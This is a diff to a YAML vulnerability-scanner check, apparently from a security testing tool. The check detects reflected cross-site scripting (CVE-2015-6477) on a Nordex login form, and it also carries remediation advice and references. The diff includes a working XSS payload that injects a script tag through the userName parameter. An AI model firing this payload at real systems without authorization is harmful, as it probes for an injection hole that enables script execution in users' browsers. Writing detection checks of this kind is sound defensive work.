@@ -7,22 +7,30 @@ Enabled: true
 Level: medium
 RequestConfigs:
   - Method: POST
-    Url: '/login'
+    Url: /login
     Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; rv:78.0) Gecko/20100101 Firefox/78.0
-    PostData: |-
-      connection=basic&userName=admin%27%22%29%3B%7D%3C%2Fscript%3E%3Cscript%3Ealert%28%27{{randstr}}%27%29%3C%2Fscript%3E&pw=nordex&language=en
-    Remark: 'nuclei 语料原始请求（已归一化）'
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    PostData: connection=basic&userName=admin%27%22%29%3B%7D%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E&pw=nordex&language=en
+    Remark: 登录表单 userName 参数注入 </script><script>alert(document.domain)</script>，检查是否原样反射（nuclei CVE-2015-6477 同口径）
 MatchRules:
+  - MatchType: status
+    ResponseIndex: -100
+    Target: status
+    Condition: equals
+    Content: '200'
+    Logic: and
   - MatchType: text
-    ResponseIndex: -1
-    Target: header
-    Condition: contains_any
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_all
     Content: |-
-      text/html
+      </script><script>alert(document.domain)</script>
+      var detailParams
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 75
+Confidence: 85
 Author: TestSecScan
 CweId: 'CWE-79'
 CvssScore: '6.5'
@@ -39,6 +47,9 @@ Solution: |-
   对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2015/CVE-2015-6477.yaml
+  https://seclists.org/fulldisclosure/2015/Dec/117
+  判定依据（nuclei 同口径）：状态码 200 且响应体同时含未转义的注入串与 Nordex 登录页特征 var detailParams（原规则仅匹配响应头 text/html）
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=130748
 PocType: yaml
 PocNum: 1
